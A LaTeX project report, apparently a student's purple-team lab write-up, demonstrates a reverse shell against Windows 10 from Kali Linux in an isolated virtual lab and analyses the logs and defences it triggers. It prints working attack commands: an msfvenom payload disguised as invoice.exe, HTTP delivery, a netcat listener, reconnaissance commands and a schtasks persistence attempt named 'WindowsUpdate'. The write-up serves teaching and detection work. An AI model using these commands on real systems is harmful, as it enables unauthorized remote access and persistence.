@@ -1,0 +1,296 @@
+\documentclass[12pt,a4paper]{article}
+\usepackage[margin=1in]{geometry}
+\usepackage{graphicx}
+\usepackage{float}
+\usepackage{hyperref}
+\usepackage{titlesec}
+\usepackage{fancyhdr}
+\usepackage{listings}
+\usepackage{xcolor}
+\usepackage{booktabs}
+\usepackage{array}
+\usepackage{setspace}
+\usepackage{tikz}
+\onehalfspacing
+\lstset{
+  basicstyle=\ttfamily\small,
+  backgroundcolor=\color{gray!10},
+  frame=single,
+  breaklines=true,
+  keywordstyle=\color{blue},
+  commentstyle=\color{green!60!black},
+}
+\pagestyle{fancy}
+\fancyhf{}
+\rhead{Cybersecurity Project}
+\lhead{Reverse Shell Analysis}
+\rfoot{\thepage}
+\title{\textbf{Analysis of Reverse Shell Attack and Detection using Kali Linux and Windows 10}}
+\author{V Ramya Balaa}
+\begin{document}
+\maketitle
+\tableofcontents
+\newpage
+% ─────────────────────────────────────────────
+\section{Abstract}
+% ─────────────────────────────────────────────
+Remote access attacks represent one of the most persistent challenges in endpoint security, and the reverse shell remains a technique that attackers return to precisely because it is reliable, adaptable, and difficult to block at the network perimeter. This project builds a working demonstration of that technique within a closed virtual lab — Kali Linux acting as the attacker, Windows 10 as the target — and uses it as a lens through which both offensive execution and defensive response can be examined side by side.
+
+The work follows a Purple Team structure, meaning that the same scenario is analyzed from two opposing vantage points simultaneously. On the offensive side, a reverse TCP payload is crafted, hosted, and delivered to the victim machine, resulting in an interactive remote shell. On the defensive side, Windows audit logs, network state snapshots, and endpoint security responses are collected and interpreted to determine what evidence the attack left behind and at what point it could have been stopped.
+
+Findings from this experiment show that even a basic, unmodified payload produces a traceable footprint across multiple log sources. Browser warnings, antivirus detection, and user privilege restrictions each independently limited what the attacker could accomplish after gaining access. The project concludes with a set of practical recommendations for strengthening detection coverage, including SIEM correlation rules aligned with the MITRE ATT\&CK framework.
+% ─────────────────────────────────────────────
+\section{Introduction}
+% ─────────────────────────────────────────────
+Gaining unauthorized access to a remote machine has always been a central goal in offensive security. Over the decades, the methods for doing so have shifted considerably — from exploiting open services directly accessible over the internet, to more nuanced techniques that work around the defenses organizations have put in place. The reverse shell sits firmly in the latter category. Rather than having the attacker reach into the victim's network, a reverse shell causes the victim's own machine to reach out, establishing a connection that most firewalls are configured to allow by default.
+
+What makes this technique particularly relevant to study is that it is not exotic or specialized. It appears in penetration test reports, threat actor playbooks, red team exercises, and real-world incident response cases with regular frequency. Security teams encounter it across industries and operating systems. For that reason, understanding how it is constructed, how it behaves on a live system, and what evidence it produces in system logs is a foundational skill for anyone working in cybersecurity.
+
+This project was designed with that practical goal in mind. Rather than treating the attack and defense as separate disciplines, the experiment deliberately runs them in parallel. Every step the attacker takes is immediately examined from a defender's perspective: what did that action create in the logs, what network artifact did it leave, and what would have stopped it under more restrictive configurations? This dual-perspective approach, often called Purple Teaming, produces more actionable knowledge than either offensive or defensive analysis alone.
+
+The environment used is entirely virtual and isolated. Kali Linux provides the attacker's toolkit; Windows 10 represents the target endpoint. Tools involved include \texttt{msfvenom} for payload generation, Python's built-in HTTP server for delivery, and Netcat as the listener. Detection analysis relies on Windows Event Viewer and \texttt{netstat} output collected from the victim machine during and after the attack.
+% ─────────────────────────────────────────────
+\section{Objectives}
+% ─────────────────────────────────────────────
+This project was structured around a set of concrete goals spanning both the offensive and defensive phases of the experiment:
+\begin{itemize}
+    \item Recreate a functional reverse shell attack from start to finish within a safe, isolated virtual environment, covering payload creation, delivery, and listener operation.
+    \item Examine the specific options available in \texttt{msfvenom} for generating Windows-compatible reverse TCP payloads, and understand the role each configuration parameter plays in the resulting executable.
+    \item Use Python's HTTP server as a lightweight delivery mechanism and assess how it mirrors real-world payload hosting scenarios.
+    \item Capture and interact with a live reverse shell session on the Kali listener, performing basic post-exploitation reconnaissance to understand the access level obtained.
+    \item Observe and document how Windows 10's built-in security features respond to the payload at download time and at execution time.
+    \item Inspect active network connections on the victim using \texttt{netstat} and identify how the established reverse shell connection appears in that output.
+    \item Collect and interpret Windows Security Event logs, identifying the specific Event IDs generated during each phase of the attack.
+    \item Correlate attacker actions with corresponding log entries to build a complete picture of the attack's visibility from a Blue Team standpoint.
+    \item Map observed attack behaviors to techniques catalogued in the MITRE ATT\&CK framework.
+    \item Propose realistic follow-on work for improving detection coverage, including SIEM integration and behavioral alerting.
+\end{itemize}
+% ─────────────────────────────────────────────
+\section{Tools and Technologies}
+% ─────────────────────────────────────────────
+Each tool used in this experiment was selected because it reflects what is actually used in professional penetration testing and security operations — not because it is the simplest available option. The table below provides an overview.
+\begin{table}[H]
+\centering
+\renewcommand{\arraystretch}{1.4}
+\begin{tabular}{>{\bfseries}p{3.8cm} p{9.5cm}}
+\toprule
+Tool & Role in Experiment \\
+\midrule
+Kali Linux & Attacker operating system. Provides Metasploit, Netcat, and Python in a single penetration testing distribution. \\
+Windows 10 & Victim operating system. Represents a standard user endpoint with default security configuration. \\
+msfvenom & Generates the malicious executable. Part of the Metasploit Framework, it combines payload selection and output formatting in a single command. \\
+Netcat & Opens the TCP listener on the attacker machine. Once the payload executes on the victim, the reverse connection terminates at this listener. \\
+Python HTTP Server & Hosts the payload file over HTTP, allowing the victim to download it via browser as if retrieving a file from a web server. \\
+Windows Event Viewer & The primary log analysis tool on the victim machine. Used to review Security, System, and Application event logs generated during the attack. \\
+netstat & A built-in network utility used to inspect active TCP connections on the victim, confirming the established reverse shell session. \\
+\bottomrule
+\end{tabular}
+\caption{Tools used across the offensive and defensive phases of the experiment}
+\end{table}
+% ─────────────────────────────────────────────
+\section{Lab Environment}
+% ─────────────────────────────────────────────
+The entire experiment ran within a virtualized environment to ensure complete isolation from external networks. Both machines were hosted on the same physical workstation using a Type-2 hypervisor and were connected exclusively through a host-only virtual network adapter. This configuration allows full TCP/IP communication between the two machines while preventing any traffic from reaching the internet or the host machine's LAN.
+\begin{itemize}
+    \item \textbf{Attacker Machine:} Kali Linux, assigned IP \texttt{192.168.29.114}. Allocated 4 GB RAM and 2 virtual CPU cores.
+    \item \textbf{Victim Machine:} Windows 10, assigned IP \texttt{192.168.29.116}. Allocated 4 GB RAM and 2 virtual CPU cores.
+    \item \textbf{Network:} Host-only adapter. No internet access on either machine during the experiment.
+\end{itemize}
+Before beginning the attack sequence, connectivity between the two machines was verified by sending ICMP echo requests from Kali to the Windows machine. Successful replies confirmed that the virtual network was operational and that port filtering was not interfering with basic communication.
+
+Windows Defender's real-time protection was selectively managed during the payload execution phase. The decision to partially disable it was intentional — it allowed the experiment to demonstrate what happens when a payload reaches execution, and then separately documented how Defender would have responded had it been fully active. This approach gave visibility into both a defended and a partially undefended state.
+% ─────────────────────────────────────────────
+\section{Architecture Diagram}
+% ─────────────────────────────────────────────
+\begin{figure}[H]
+\centering
+\begin{tikzpicture}[
+node distance=4cm,
+every node/.style={draw, rectangle, rounded corners, minimum width=3cm, minimum height=1cm, align=center}
+]
+\node (attacker) {Kali Linux \\ 192.168.29.114};
+\node (server) [below of=attacker] {HTTP Server \\ Port 8080};
+\node (victim) [right of=attacker, xshift=4cm] {Windows 10 \\ 192.168.29.116};
+\node (listener) [below of=victim] {Netcat Listener \\ Port 4444};
+\draw[->] (attacker) -- node[left]{Hosts Payload} (server);
+\draw[->] (server) -- node[above]{Download invoice.exe} (victim);
+\draw[->] (victim) -- node[right]{Reverse Shell Connection} (listener);
+\end{tikzpicture}
+\caption{Architecture of Reverse Shell Attack in Virtual Lab (Kali $\rightarrow$ HTTP $\rightarrow$ Windows $\rightarrow$ Reverse Shell)}
+\end{figure}
+% ─────────────────────────────────────────────
+\section{Attack Methodology}
+% ─────────────────────────────────────────────
+\subsection{Payload Generation}
+The attack began on the Kali machine with the creation of a malicious Windows executable using \texttt{msfvenom}. The command used was:
+\begin{lstlisting}[language=bash, caption=Generating the reverse TCP payload with msfvenom]
+msfvenom -p windows/shell_reverse_tcp LHOST=192.168.29.114 LPORT=4444 -f exe > invoice.exe
+\end{lstlisting}
+Each argument in this command serves a specific purpose. The \texttt{-p} flag selects the payload module — \texttt{windows/shell\_reverse\_tcp} is a single-stage payload that, when executed on a Windows host, opens a TCP socket and connects back to the IP and port provided. \texttt{LHOST} is set to the attacker's IP address so the victim knows where to call home. \texttt{LPORT=4444} specifies the port that will be listening for that incoming connection. The \texttt{-f exe} flag tells \texttt{msfvenom} to package everything into a standard Windows PE executable, and the output is redirected into a file named \texttt{invoice.exe}.
+
+The filename was chosen deliberately. In social engineering scenarios, file names that suggest routine business activity — invoices, receipts, shipping confirmations — are more likely to be opened without suspicion than files with generic names like \texttt{payload.exe} or \texttt{shell.exe}. This naming decision reflects how real threat actors operate.
+\subsection{Hosting the Payload}
+With the executable ready, the next step was making it reachable from the victim machine. Python's built-in HTTP server provided the simplest path to doing this:
+\begin{lstlisting}[language=bash, caption=Starting a lightweight HTTP file server on the attacker machine]
+python3 -m http.server 8080
+\end{lstlisting}
+Running this command in the same directory as \texttt{invoice.exe} immediately made the file downloadable at \texttt{http://192.168.29.114:8080/invoice.exe}. From the victim machine's browser, navigating to that URL was enough to trigger a download prompt. This mirrors the delivery mechanism used in many real-world attacks, where payloads are hosted on attacker-controlled infrastructure or compromised legitimate servers and delivered to victims through phishing links.
+\subsection{Setting Up the Listener}
+For the reverse shell to succeed, the attacker's machine needed an open port waiting to receive the incoming connection before the payload executed. Netcat was configured to listen on port 4444:
+\begin{lstlisting}[language=bash, caption=Opening a Netcat listener on the attacker machine]
+nc -lvnp 4444
+\end{lstlisting}
+The \texttt{-l} flag puts Netcat into listen mode. \texttt{-v} enables verbose output, which prints connection details as they occur. \texttt{-n} tells Netcat to skip DNS resolution, avoiding delays that could interfere with the connection. \texttt{-p 4444} sets the listening port to match what was hardcoded into the payload. With this command running, the attacker's machine was ready to accept the reverse connection the moment the victim executed the file.
+\subsection{Payload Execution on the Victim Machine}
+The victim was directed — in the context of a simulated social engineering scenario — to download \texttt{invoice.exe} from the HTTP server and open it. When the file was run, it executed silently: no window appeared, no error was shown. In the background, the payload connected outbound to \texttt{192.168.29.114:4444}, and the Netcat terminal on the Kali machine immediately showed the incoming connection along with a Windows command prompt.
+
+It is worth noting that Microsoft Edge displayed a security warning during the download step, identifying the file as potentially unsafe. This warning had to be dismissed manually before the download could proceed. That behavior is discussed in more detail in the detection section.
+% ─────────────────────────────────────────────
+\section{Results and Observations}
+% ─────────────────────────────────────────────
+\subsection{Establishing the Reverse Shell}
+The moment \texttt{invoice.exe} ran on the victim, the Netcat listener on the attacker machine produced the following output:
+\begin{lstlisting}[caption=Reverse shell session received on attacker machine]
+connect to [192.168.29.114] from [192.168.29.116] 52019
+Microsoft Windows [Version 10.0.19045.4894]
+(c) Microsoft Corporation. All rights reserved.
+C:\Users\victim\Downloads>
+\end{lstlisting}
+This confirmed a live, interactive Windows command shell running within the context of the victim's user session. The attacker was now operating as that user, with full access to anything that user could access. Initial reconnaissance commands were run to understand the scope of access:
+\begin{lstlisting}[language=bash, caption=Post-exploitation reconnaissance commands]
+whoami
+hostname
+ipconfig /all
+systeminfo
+dir C:\Users\
+tasklist
+\end{lstlisting}
+The output of \texttt{whoami} showed the victim's standard user account — not an administrator. \texttt{systeminfo} revealed the OS version, installed hotfixes, and hardware configuration. \texttt{tasklist} listed running processes, which could be used in a real attack to identify security tools and decide whether to attempt evasion.
+
+Privilege escalation attempts failed due to the lack of administrative rights on the victim account, confirming that the shell operated under standard user context throughout the session.
+\subsection{Network State on the Victim}
+Running \texttt{netstat} on the victim machine during the active session produced the following:
+\begin{lstlisting}[language=bash, caption=Active TCP connection visible on the victim via netstat]
+netstat -an | findstr 4444
+TCP 192.168.29.116:52019 192.168.29.114:4444 ESTABLISHED
+\end{lstlisting}
+This output is exactly what a Blue Team analyst or SIEM rule would look for when hunting for reverse shell activity. Port 4444 has no legitimate business use on a standard desktop workstation, and an \texttt{ESTABLISHED} outbound connection to an external IP on that port would be a strong indicator of compromise. In environments where egress filtering is applied, a connection like this would either be blocked or would generate an automatic alert.
+\subsection{Privilege Assessment and Persistence Attempt}
+After confirming access, an attempt was made to establish persistence by registering the payload as a scheduled task that would run automatically at logon:
+\begin{lstlisting}[language=bash, caption=Failed attempt to create a scheduled task for persistence]
+schtasks /create /sc onlogon /tn "WindowsUpdate" /tr "C:\Users\victim\Downloads\invoice.exe" /ru SYSTEM
+ERROR: Access is denied.
+\end{lstlisting}
+The \texttt{Access is denied} error was the result of the shell running under a standard user account. Creating scheduled tasks in the SYSTEM context, modifying protected registry keys, or installing services all require administrative privileges that this user did not hold. This failure demonstrated in concrete terms how much the principle of least privilege limits an attacker's options even after they have gained a foothold. Antivirus detection also occurred when the payload was first placed on the system, further restricting execution.
+\subsection{File System Access}
+Although system-level persistence was blocked, the attacker was still able to browse the victim's user directories freely. Desktop files, downloads, documents, and browser profile data were all readable. In a real engagement, this level of access would be sufficient to locate sensitive personal files, stored passwords, or cached credentials — none of which require administrator rights to read.
+% ─────────────────────────────────────────────
+\section{Screenshots Section}
+% ─────────────────────────────────────────────
+\begin{figure}[H]
+\centering
+\includegraphics[width=0.9\textwidth]{images/reverse_shell.png}
+\caption{Reverse shell established between victim and attacker}
+\end{figure}
+
+\begin{figure}[H]
+\centering
+\includegraphics[width=0.9\textwidth]{images/msfvenom.png}
+\caption{Payload generation on Kali Linux using msfvenom}
+\end{figure}
+
+\begin{figure}[H]
+\centering
+\includegraphics[width=0.9\textwidth]{images/http_server.png}
+\caption{Python HTTP server hosting the malicious executable}
+\end{figure}
+
+\begin{figure}[H]
+\centering
+\includegraphics[width=0.9\textwidth]{images/netstat.png}
+\caption{Established reverse shell connection visible in netstat on Windows 10}
+\end{figure}
+
+\begin{figure}[H]
+\centering
+\includegraphics[width=0.9\textwidth]{images/event_4624.png}
+\caption{Event ID 4624 — Successful logon recorded in Windows Event Viewer}
+\end{figure}
+
+\begin{figure}[H]
+\centering
+\includegraphics[width=0.9\textwidth]{images/event_4672.png}
+\caption{Event ID 4672 — Special privileges assigned during logon}
+\end{figure}
+
+\begin{figure}[H]
+\centering
+\includegraphics[width=0.9\textwidth]{images/browser_block.png}
+\caption{Browser security warning blocking the suspicious payload download}
+\end{figure}
+% ─────────────────────────────────────────────
+\section{Log Analysis}
+% ─────────────────────────────────────────────
+Windows Event Viewer recorded several events during the attack that, taken together, tell the story of the intrusion from the system's perspective. Each Event ID corresponds to a specific system action, and the combination of IDs generated during a short time window creates a pattern that Blue Team analysts can recognize and respond to.
+\subsection{Event ID 4624 — Account Logon Success}
+Every time a user account successfully authenticates and starts a session on a Windows machine, Event ID 4624 is written to the Security log. During this experiment, this event fired when the payload began executing under the victim's account. The log entry recorded the account name, logon type, and a logon ID that can be used to link subsequent events to the same session.
+
+On its own, a 4624 event is unremarkable. In context — particularly when followed closely by unusual process creation events — it becomes part of a recognizable attack signature.
+\subsection{Event ID 4688 — A New Process Was Created}
+This is one of the most informative events for tracking attacker behavior. Event ID 4688 is generated each time a process is spawned, and when command-line auditing is enabled, it also records the full command-line arguments used. During the experiment, this event captured the launch of \texttt{invoice.exe} from \texttt{explorer.exe}, the subsequent spawning of \texttt{cmd.exe}, and reconnaissance utilities such as \texttt{netstat.exe} and \texttt{whoami.exe}.
+\subsection{Event ID 4672 — Special Privileges Assigned to New Logon}
+Event ID 4672 fires when a newly created logon session is assigned one or more sensitive privileges. In this experiment, this event appeared during the initial logon phase and serves as a useful indicator when combined with other events to detect potential privilege escalation attempts.
+\subsection{Consolidated Event Summary}
+\begin{table}[H]
+\centering
+\renewcommand{\arraystretch}{1.4}
+\begin{tabular}{>{\bfseries}c p{9.5cm}}
+\toprule
+Event ID & What It Indicates in This Context \\
+\midrule
+4624 & Logon session started — baseline for correlating subsequent events \\
+4688 & Process creation chain: \texttt{invoice.exe} $\rightarrow$ \texttt{cmd.exe} \\
+4672 & Sensitive privileges recorded at logon; escalation indicator when unexpected \\
+\bottomrule
+\end{tabular}
+\caption{Security Event IDs captured during the attack and their significance}
+\end{table}
+% ─────────────────────────────────────────────
+\section{Detection Mechanisms}
+% ─────────────────────────────────────────────
+\subsection{Microsoft Edge SmartScreen}
+Before the payload could execute, it first had to be downloaded. Microsoft Edge identified \texttt{invoice.exe} as a file that is not commonly downloaded and presented the user with a warning, offering options to delete or keep the file. This is SmartScreen's reputation-based filtering at work — files that lack a positive reputation history are flagged before they reach the filesystem.
+
+In a real-world scenario, this warning stops a significant portion of potential victims. Users who are trained to recognize these prompts and understand why they appear would not proceed. For this experiment, the warning was manually dismissed to continue the demonstration.
+\subsection{Windows Defender Antivirus}
+The payload generated by \texttt{msfvenom} without any encoding or obfuscation was flagged by Windows Defender's real-time protection when the file landed in the Downloads folder. Defender identified it as a known malicious signature and quarantined it before it could be opened.
+
+To proceed with the execution phase, real-time protection was temporarily suspended. This is an important observation: the same payload that succeeded in this experiment would fail against a fully active and up-to-date Defender installation. It illustrates that signature-based AV remains a valid first line of defense, though its limitations appear when payloads are obfuscated or when defenders rely on it exclusively without behavioral monitoring.
+\subsection{Privilege Boundaries as a Containment Layer}
+The failed \texttt{schtasks} command was not a coincidence — it was a direct consequence of the victim account operating under standard user privileges. Windows User Account Control (UAC) and the underlying token permission model prevented the attacker from writing to protected registry hives, creating system-context scheduled tasks, modifying service configurations, or accessing other users' profile directories.
+
+This outcome reinforces a principle that is easy to state but sometimes difficult to enforce in practice: users should not have administrative rights unless their job requires it. In this experiment, the absence of those rights turned a complete system compromise into a limited, contained intrusion.
+\subsection{Network-Level Indicators}
+The outbound TCP connection on port 4444 was visible from the victim machine via \texttt{netstat}. In an environment with outbound firewall rules or a network-based IDS, this connection would have been either blocked or logged as suspicious. Port 4444 has no standard service assignment, and connections from endpoint machines to non-standard high ports on external IPs are exactly the kind of traffic that network monitoring tools are designed to flag.
+% ─────────────────────────────────────────────
+\section{Conclusion}
+% ─────────────────────────────────────────────
+Running this experiment from both sides of the attack produced a clearer understanding of how a reverse shell actually behaves on a modern Windows 10 system than either a purely theoretical review or a purely practical red team exercise would have. The attack worked — the shell connected, commands ran, and the attacker had real access to the victim's environment. But it also ran into meaningful resistance at multiple points: the browser flagged the download, Defender identified the file, privilege restrictions blocked persistence, and a trail of log entries documented every significant action.
+
+None of these controls was individually sufficient to stop the attack. SmartScreen can be bypassed by a determined user. Defender can be disabled or evaded with an obfuscated payload. Privilege restrictions prevented persistence but did not prevent access entirely. Logs captured everything but would not have generated an alert without a SIEM to act on them. The takeaway is not that Windows 10 is poorly defended — it is that layered security is the mechanism through which these individual controls become collectively effective.
+
+For defenders, the most important lesson is that visibility comes before response. The logs were there. The network connection was visible in \texttt{netstat}. The process chain was recorded. What was missing in this lab scenario was the infrastructure to process those signals and act on them in real time. Building that infrastructure — through SIEM deployment, alert tuning, and correlation rule development — is where the practical value of exercises like this one lies.
+% ─────────────────────────────────────────────
+\section{Future Work}
+% ─────────────────────────────────────────────
+Several directions would meaningfully extend what was accomplished here:
+\begin{itemize}
+    \item \textbf{SIEM Deployment and Rule Development:} Setting up an ELK Stack or Splunk instance to ingest the Windows Security logs from this experiment would make it possible to build and test correlation rules against real attack data. Rules targeting the specific Event ID sequences observed here — particularly the 4688 chain — could be validated against the captured logs before being deployed in a production environment.
+    \item \textbf{Payload Obfuscation Testing:} The payload used in this experiment was unmodified and was reliably caught by Windows Defender. Testing encoded variants (using \texttt{msfvenom}'s built-in encoders) or custom-packed executables against multiple AV solutions would reveal how far signature-based detection actually reaches and where behavioral analysis becomes necessary.
+    \item \textbf{Privilege Escalation Scenarios:} This experiment demonstrated what an attacker can do as a standard user. A natural extension would be to explore common local privilege escalation techniques and observe how the resulting elevated session changes both the attack surface and the detection profile.
+    \item \textbf{Network-Layer Detection:} Deploying Suricata or Snort on the virtual network segment and configuring rules for reverse shell traffic patterns would add a network-based detection layer that operates independently of host logs. This is particularly valuable in scenarios where endpoint logging has been disabled or tampered with by the attacker.
+    \item \textbf{Behavioral Anomaly Detection with ML:} Collecting baseline process and network telemetry from a clean Windows 10 session, then training a simple anomaly detection model on that data, would make it possible to flag the deviations introduced by the reverse shell — the unusual parent-child process relationship, the non-standard outbound connection — without relying on known-bad signatures.
+    \item \textbf{Phishing-Based Delivery Simulation:} The delivery step in this experiment was direct and unrealistic — the victim was simply told to download the file. Introducing a simulated phishing email with a convincing pretext, tracking whether the recipient opened it, and measuring the effect of security awareness training on click rates would add a human-factors dimension to the analysis.
+    \item \textbf{Incident Response Playbook Development:} Using the log evidence and network artifacts collected here as a foundation, a structured incident response playbook could be written for this specific attack type — covering initial detection, containment steps, evidence preservation, and post-incident reporting.
+\end{itemize}
+\end{document}
